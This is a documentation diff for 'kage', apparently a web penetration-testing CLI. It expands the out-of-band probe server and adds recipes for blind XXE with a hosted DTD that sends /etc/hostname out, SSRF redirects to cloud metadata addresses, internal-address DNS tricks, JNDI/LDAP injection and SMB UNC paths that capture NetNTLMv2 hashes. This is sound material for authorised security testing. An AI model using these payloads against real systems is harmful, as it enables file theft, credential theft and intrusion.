@@ -23,7 +23,7 @@ Sends and jobs hit the target for real: confirm the scope first, and set `kage c
 | crawl | `kage job start crawl --url https://t.com/ [--max-pages 500 --max-depth 5] [--browser PROFILE] [--persona P]` (scope-bounded; pages recorded as origin `spider`) |
 | active checks | `kage job start scan --from ID --host H` runs all built-in checks (`--builtin sqli,xss,xss-stored,xxe,ldap,graphql,…` to pick; `scan.rules` lists them, kind=active, with their issue rules and `scope` — host checks run once per origin): 52 checks over 91 rules incl. stored/blind XSS, XML/SOAP insertion points, JWT, CORS, cache poisoning, hidden files; `--strength low\|medium\|high`; own checks: `--checks dir/` (`fn check(ex)` over `scan.points(ex.id)` / `scan.probe(ex.id, point, payload, #{method, path, set_header, del_header, body, raw})`, returning issue maps with `cwe`, `remediation`); `{{oast:<rule>}}` probe hits are filed under that rule |
 | authz matrix | `kage authz matrix --from ID1,ID2 --personas alice,bob` (or `--accounts`); verdicts denied/same/public/differs; live: `kage job start authz_live --personas alice,bob [--host H] [--methods GET,POST]` replays new traffic as each persona until `kage job cancel N` (not allowed in `kage plan`) |
-| out-of-band | `kage oast new [--label L]`, `kage oast poll [PROBE] --wait 30`; `kage oast get HIT_ID` (whole request + response); `{{oast}}` in any sent request |
+| out-of-band | `kage oast new [--label L] [--domain D] [--short] [--status N] [--header 'Name: value']... [--body S] [--delay S] [--path P]` (returns `probe`, `domain`, `nonce`, ready `url`, `payloads` http/https/mail/ldap/ftp/smb); `kage oast upload --file F` or `--name N --text S\|--base64 B` (hosts a file, returns its URLs; fetches are hits of a new probe); `kage oast check` (end-to-end server check + one sentence per problem); `kage oast poll [PROBE] [--wait 30] [--shared]` (`unattributed` counts shared hits of no probe; `--shared` lists them); `kage oast ls` (probes with ready URL, hosted file, hits); `kage oast get HIT_ID` (whole request/response and `source`: session, shared, wildcard); `{{oast}}` in any sent request |
 | findings | `kage issue ls [--severity medium]`, `issue show N`, `issue add TITLE --severity high --exchange ID [--cwe 79]`, `issue set N --state confirmed`; `kage issue report --format sarif\|json\|md\|html\|pdf --out F [--browser PROFILE]` (pdf needs `--out`) |
 
 ## 4. Protocols
@@ -47,6 +47,22 @@ Sends and jobs hit the target for real: confirm the scope first, and set `kage c
 - **Injection / fuzz**: `kage job start intruder --from ID --marker ORIGINAL --payloads @p.txt`,
   then `kage job rows N --sort anomaly --limit 20` and `kage show` the outliers.
 - **Blind / OAST**: `{{oast}}` in a header or body; `kage oast poll` names the carrying exchange.
+- **Blind XXE with a hosted DTD** (two probes): `kage oast new --label data` gives the host for the data, then
+  `kage oast upload --name x.dtd --text '<!ENTITY % f SYSTEM "file:///etc/hostname"><!ENTITY % e "<!ENTITY &#x25; x SYSTEM '"'"'http://<data-host>/?d=%f;'"'"'>">%e;%x;'`
+  gives the DTD's URL; send `<!DOCTYPE x [<!ENTITY % d SYSTEM "<dtd-url>"> %d;]>`. The fetch of the DTD is a hit of the upload's probe,
+  the file content one of the data probe. Hosted files are served as downloads (`application/octet-stream`): a page or script for a
+  browser goes into `kage oast new --header 'Content-Type: text/html' --body '…'`.
+- **SSRF through a redirect answer**: `kage oast new --status 302 --header 'Location: http://169.254.169.254/latest/meta-data/'`
+  returns a ready URL; the filter sees the probe's host, a fetcher that follows redirects goes on to the internal address.
+- **Names of internal addresses**: `aws.`, `alibaba.`, `oracle.` and `localhost.` directly in front of a domain of the server (not of a
+  probe host) resolve to 169.254.169.254, 100.100.100.200, 192.0.0.192 and 127.0.0.1, for filters that look at the URL only. Such a
+  lookup names no probe: the proof is what the target answers.
+- **JNDI over LDAP**: put `payloads.ldap` (`ldap://<id>.<domain>/<id>`) in `${jndi:…}`: the LDAP search names the id and is a hit of the
+  probe, next to the DNS lookup. A bind that carries the id in its user name arrives as a shared hit linked to the probe.
+- **UNC paths over SMB**: put `payloads.smb` (`\\<id>.<domain>\share`) in a path a Windows host touches; the DNS lookup of the probe
+  host is the proof, the NetNTLMv2 capture a shared hit linked by the id inside it. A capture naming no probe appears only under
+  `oast poll --shared` (`unattributed`): strangers scan 445 all day, so link it by source address, time or the captured user name.
+- **Short probes** (`kage oast new --short`, server with `-wildcard`): 4-character names for inputs that take few characters.
 - **Race / smuggling**: `kage job start intruder --from ID --example race-single-packet-attack`
   (or `smuggle-detect`).
 - **WebSocket repeater**: `kage ws open wss://t.com/ws --from HANDSHAKE_ID` (copies the recorded
